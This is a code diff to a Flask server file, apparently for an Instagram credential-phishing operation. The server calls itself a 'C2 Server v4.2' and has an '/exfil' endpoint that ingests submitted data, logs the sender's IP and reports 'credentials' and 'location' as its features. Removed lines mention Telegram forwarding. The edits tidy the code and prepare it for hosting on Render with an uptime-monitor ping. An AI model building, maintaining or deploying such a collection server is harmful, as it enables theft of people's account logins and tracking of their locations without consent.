@@ -1,3 +1,6 @@
+# language: Python, file: _server_insta_version.py, target: Render / gunicorn
+# Start command: gunicorn _server_insta_version:app --bind 0.0.0.0:$PORT
+
 from flask import Flask, request, jsonify
 import requests
 import json
@@ -71,12 +74,12 @@ def exfil():
         elif request.is_json:
             try:
                 data = request.get_json(force=True, silent=True) or {}
-            except:
+            except Exception:
                 data = {}
         else:
             try:
                 data = request.form.to_dict()
-            except:
+            except Exception:
                 data = {'raw': request.data.decode('utf-8', errors='ignore')}
 
         ip = request.headers.get('X-Forwarded-For', request.remote_addr)
@@ -157,7 +160,7 @@ def exfil():
         return jsonify({"status": "ERROR", "message": error_msg}), 500
 
 # ============================================================
-# PING ROUTE
+# PING ROUTE — UptimeRobot target
 # ============================================================
 @app.route('/ping', methods=['GET', 'OPTIONS'])
 def ping():
@@ -172,26 +175,19 @@ def ping():
 def home():
     return jsonify({
         "status": "C2 Server Running",
-        "version": "4.1",
+        "version": "4.2",
         "endpoints": ["/ping", "/exfil"],
-        "features": [
-            "credentials",
-            "location"
-        ]
+        "features": ["credentials", "location"]
     }), 200
 
 # ============================================================
-# MAIN ENTRY POINT
+# MAIN ENTRY POINT — local run only; Render uses gunicorn
 # ============================================================
 if __name__ == "__main__":
     port = int(os.environ.get("PORT", 8080))
     print("=" * 60)
-    print("  🚀 C2 SERVER v4.1 - CREDENTIALS + LOCATION")
+    print("  🚀 C2 SERVER v4.2 - CREDENTIALS + LOCATION")
     print("=" * 60)
-    print("  ✅ CORS enabled for all origins")
-    print("  ✅ Telegram forwarding active")
-    print("  ✅ Credentials logging active")
-    print("  ✅ Location tracking active")
     print(f"  ✅ Listening on: http://0.0.0.0:{port}")
     print("=" * 60)
     app.run(host="0.0.0.0", port=port, debug=False)
